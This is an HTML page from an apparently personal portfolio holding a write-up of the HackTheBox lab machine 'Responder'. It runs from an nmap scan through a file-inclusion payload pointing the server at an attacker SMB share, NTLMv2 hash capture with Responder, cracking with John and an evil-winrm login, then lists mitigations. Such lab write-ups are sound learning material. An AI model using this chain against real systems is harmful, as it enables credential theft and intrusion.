@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Responder">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Windows">
+    <meta name="machine-difficulty" content="Very Easy">
+    <meta name="machine-date" content="2025-07-29">
+    <meta name="machine-tags" content="nmap, lfi, rfi, responder, ntlm, john, evil-winrm">
+    <meta name="machine-description" content="Starting Point Tier 1. Abusing a PHP file inclusion to leak an NTLMv2 hash, cracking it and logging in over WinRM.">
+    <title>exo-exe // Responder</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Responder</h1>
+                    <p class="post-subtitle">File inclusion to capture an NTLMv2 hash, crack it and WinRM in</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 29th July 2025</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Windows</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-veryeasy">Very Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, lfi, rfi, responder, ntlm, john, evil-winrm</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>The site on port 80 included pages through a <code>page=</code> parameter. Pointing it at an SMB path on the attacking machine made the server authenticate to Responder, which captured the Administrator's NTLMv2 hash. John cracked it with rockyou, and Evil-WinRM on 5985 gave a shell.</p>
+                    <h2>Enumeration</h2>
+                    <p>We can use NMAP to scan the network:</p>
+                    <pre><code>nmap -p- --min-rate 1000 -sV 10.129.129.190
+</code></pre>
+                    <p>Network Scan Results:</p>
+                    <pre><code>Starting Nmap 7.95 ( https://nmap.org ) at 2025-07-28 02:50 BST
+Nmap scan report for 10.129.129.190
+Host is up (0.23s latency).
+Not shown: 65532 filtered tcp ports (no-response)
+PORT     STATE SERVICE    VERSION
+80/tcp   open  http       Apache httpd 2.4.52 ((Win64) OpenSSL/1.1.1m PHP/8.1.1)
+5985/tcp open  http       Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+7680/tcp open  pando-pub?
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 254.43 seconds
+</code></pre>
+                    <p>We can see three services running, one of which is a webserver, the second is WinRM and the third is Panda. When trying to access the website using the IP Address it automatically changes it to http://unika.htb. This tells us that we need to update our host file using the command:</p>
+                    <pre><code>sudo nano /etc/hosts
+</code></pre>
+                    <p>We can test LFI by editing the contents after the page= section of the URL:</p>
+                    <pre><code>http://unika.htb/index.php?page=[INSERT LFI]
+</code></pre>
+                    <h2>Foothold</h2>
+                    <p>Next we will try using an application called Responder using the following command:</p>
+                    <pre><code>git clone https://github.com/lgandx/Responder
+</code></pre>
+                    <p>And making sure the configuration has SMB On:</p>
+                    <pre><code>cat Responder.conf
+[Responder Core]
+
+; Poisoners to start
+MDNS  = On
+LLMNR = On
+NBTNS = On
+
+; Servers to start
+SQL      = On
+SMB      = On
+QUIC     = On
+RDP      = On
+Kerberos = On
+[... 99 lines trimmed ...]
+
+; Configure SSL Certificates to use
+SSLCert = certs/responder.crt
+SSLKey = certs/responder.key
+</code></pre>
+                    <p>After setting up the Responder application to running on the specific interface and opening the page directed to our IP address we will get a response:</p>
+                    <pre><code>sudo python Responder.py -I tun0
+</code></pre>
+                    <pre><code>http://unika.htb/?page=//[ATTACKING IP ADDRESS]/somefile
+</code></pre>
+                    <pre><code>[SMB] NTLMv2-SSP Client   : 10.129.95.234
+[SMB] NTLMv2-SSP Username : RESPONDER\Administrator
+[SMB] NTLMv2-SSP Hash     : Administrator::RESPONDER:5e5101fb6452b090:955074B8A51391F2173789B93CAF8750:010100000000000080221722BE00DC01ACAA41B60B57FB2400000000020008004E00460050004C0001001E00570049004E002D0049004D0041004900420054003500510045003800580004003400570049004E002D0049004D004100490042005400350051004500380058002E004E00460050004C002E004C004F00430041004C00030014004E00460050004C002E004C004F00430041004C00050014004E00460050004C002E004C004F00430041004C000700080080221722BE00DC0106000400020000000800300030000000000000000100000000200000019BC6B1CA7EF637F16F8D4016B6E3CDDF6B73301A01BAC272FC896314B46E580A001000000000000000000000000000000000000900220063006900660073002F00310030002E00310030002E00310034002E003100310032000000000000000000
+</code></pre>
+                    <p>We can take this hash into another application called John to crack it by using the commands:</p>
+                    <pre><code>john -w=/usr/share/wordlists/rockyou.txt hash.txt
+Created directory: /home/exo/.john
+Using default input encoding: UTF-8
+Loaded 1 password hash (netntlmv2, NTLMv2 C/R [MD4 HMAC-MD5 32/64])
+Will run 4 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+badminton        (Administrator)
+1g 0:00:00:00 DONE (2025-07-29 19:28) 20.00g/s 81920p/s 81920c/s 81920C/s slimshady..oooooo
+Use the &quot;--show --format=netntlmv2&quot; options to display all of the cracked passwords reliably
+Session completed.
+</code></pre>
+                    <p>Since we are targeting a Windows machine and running our attacking machine from a Linux machine which doesnt natively have access to PowerShell. We will run Evil-WinRM using the following command:</p>
+                    <pre><code>evil-winrm -i 10.129.95.234 -u administrator -p badminton
+</code></pre>
+                    <p>This then allows us to navigate around freely within the remit of the privileges of the account we have accessed. In this case it is root:</p>
+                    <pre><code>*Evil-WinRM* PS C:\Users\mike\Desktop&gt; type flag.txt
+[flag redacted]
+</code></pre>
+                    <h2>Flags</h2>
+                    <p>Flag captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>Still don't fully understand the whole PHP and NTLM but I understand that the target reaches out to the IP of the attacker after so long with the hash. I'm sure with repetition it will stick.</p>
+                    <ul>
+                        <li>Never pass user input straight into <code>include()</code>; use an allow-list of pages.</li>
+                        <li>Block outbound SMB (445) at the firewall so servers cannot authenticate to attacker hosts.</li>
+                        <li>Use long, unique passwords so captured hashes cannot be cracked from wordlists.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
